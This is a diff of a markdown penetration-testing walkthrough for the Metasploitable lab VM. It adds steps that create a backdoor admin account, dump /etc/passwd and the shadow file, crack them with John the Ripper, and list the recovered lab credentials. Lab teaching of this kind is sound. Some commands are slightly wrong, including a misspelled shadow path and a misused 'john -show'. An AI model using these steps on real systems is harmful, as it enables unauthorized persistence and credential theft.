@@ -39,6 +39,14 @@ db_nmap -v -T4 -PA -sV --version-all --osscan-guess -A -sS -p 1-65535 192.168.1.
 ```
 * Now, we can see the list of open ports by typing `services`. We can check the open ports for vulnerabilities and potentially gain access to the system.
 * A few open ports that are exploitable are ports 21, 1524, and 3306. These are not the only exploitable ports.
+
+## BurpSuite
+
+## Nessus
+
+
+# Exploiting Target Machines:
+## Metasploitable
 * We can either use Google or Metasploit's internal system to look for an exploit for each port.
 ### For **port 21 (vsftpd 2.3.4)** we can do the following:
 ```
@@ -81,14 +89,44 @@ run
 ```
 MySQL -h 192.168.1.83(TARGET IP) -u root
 ```
-
-## BurpSuite
-
-## Nessus
-
-
-# Exploiting Target Machines:
-## Metasploitable
+### Adding a Sudo User
+* We now have a couple of shells that we can open up whenever we want, but we haven't done anything with them.
+* First using one of our shells we can add an admin user so we have the credentials we need.
+```
+adduser ben
+usermod -aG admin ben
+'''
+### Finding User Information
+* Now we can try to get all the other users and passwords on the machine.
+```
+cat /etc/passwd
+cat /etc/shawdow-
+```
+* Copy and paste these lists into two different files on kali.
+* We will now use John the Ripper to combine the files.
+### John the Ripper
+* John the Ripper should already be installed on Kali 2019.
+* First we want to combine the files to unshadow them.
+```
+unshadow /root/Desktop/users /root/Desktop/shadow > unshadowed.db
+```
+* The first file path is the users file and the second is the shadow file.
+* Now we have an unshadowed file that contains both the user and the password for each user, but the password is still encrypted.
+* We can run John with the following command to decrypt the passwords.
+```
+sudo john -show /root/Desktop/unshadowed.db
+```
+* The usernames and passwords will now be plain text.
+### Results
+* We should now have the following credentials.
+```
+sys:batman
+klog:123456789
+msfadmin:msfadmin
+postgres:postgres
+user:user
+service:service
+```
 
 ## Badstore
 
